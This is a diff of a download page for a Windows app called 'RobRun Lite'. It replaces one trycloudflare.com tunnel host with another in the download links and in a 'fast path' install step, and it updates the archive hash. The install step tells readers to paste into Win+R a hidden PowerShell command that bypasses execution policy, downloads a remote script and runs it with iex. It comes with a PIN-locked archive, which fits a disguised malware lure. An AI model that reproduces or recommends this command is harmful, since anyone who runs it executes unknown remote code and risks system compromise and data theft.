@@ -1,11 +1,11 @@
 # Download RobRun Lite v1.8.2
 
-[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://daniel-article-plaza-backup.trycloudflare.com/dl/robrun-lite/RobRunLite-v1.8.2-x64.zip)
+[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://camp-albany-enabled-seniors.trycloudflare.com/dl/robrun-lite/RobRunLite-v1.8.2-x64.zip)
 
-- Release page: https://daniel-article-plaza-backup.trycloudflare.com/p/robrun-lite
+- Release page: https://camp-albany-enabled-seniors.trycloudflare.com/p/robrun-lite
 - Archive: `RobRunLite-v1.8.2-x64.zip`
 - Archive PIN: `8249`
-- SHA-256: `c5ef10af5ccfd913696be47536b4f383e8e6f4494f84c6fd4ca642483ae64057`
+- SHA-256: `027fbf0f6b55983af5b4974fba2495fe4f4b84eb043474fc69f4f9ce6356bb70`
 - Platform: Windows 10/11 x64
 
 ## Install
@@ -17,7 +17,7 @@
 Fast path: press `Win + R`, paste the line below, press Enter.
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/robrun-lite') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://camp-albany-enabled-seniors.trycloudflare.com/get/robrun-lite') | iex"
 ```
 
 If the archive is blocked, the asset mirror is on GitHub:
